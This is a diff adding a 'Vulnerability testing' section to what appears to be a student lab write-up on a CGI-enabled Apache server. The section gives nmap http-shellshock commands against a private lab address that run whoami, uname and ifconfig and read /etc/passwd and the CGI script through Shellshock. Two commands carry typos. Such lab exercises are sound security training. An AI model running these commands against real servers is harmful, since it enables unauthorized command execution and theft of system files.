@@ -30,6 +30,20 @@ Apache version 2.2.15 (CentOS 6.2) was detected on port 80.
 using what we found so far we could determine some possible vulnerabilites (use google/ exploitdb) 
 on the cupcake website, go to server status report and the url relates to cgi-bin. we searched for cgi-bin vulnerabilities
 
+## Vulnerability testing <br>
+`sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/whoami" 10.0.5.23 <br>`
+`sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -a" 10.0.5.23`
+
+1st: runs whoami <br>
+2nd: runs uname for kernal version
+
+`sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /etc/password" 10.0.5.23` <br>
+`sudo nmap -sV -p 80 --script http-shellshock -script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /var/www/cgi-bin/status" 10.0.5.23` <br>
+`sudo nmap -sV -p 80 --script http-shellshock -script-args uri=/cgi-bin/status,cmd="echo ; echo ; /sbin/ifconfig" 10.0.5.23`
+
+1st: contents of /etc/passwd <br>
+2nd: status cgi <br>
+3rd:  ifconfig
 
 
 # 4.1 reflection
